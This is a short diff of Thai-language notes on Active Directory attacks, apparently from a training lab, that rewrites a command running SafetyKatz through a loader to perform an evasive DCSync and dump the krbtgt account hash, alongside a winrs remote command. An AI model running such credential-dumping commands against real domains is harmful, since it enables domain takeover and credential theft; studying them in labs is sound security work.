@@ -65,7 +65,7 @@ winrs -r:dcorp-dc cmd /c "set username && set computername"
 
 Dump แค่ krbtgt
 ```Powershell
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsync /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /user:dcorp\krbtgt" "exit"
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsync /domain:tech.corp /dc:tech-dc /user:dcorp\krbtgt" "exit"
 ```
 
 ```powershell
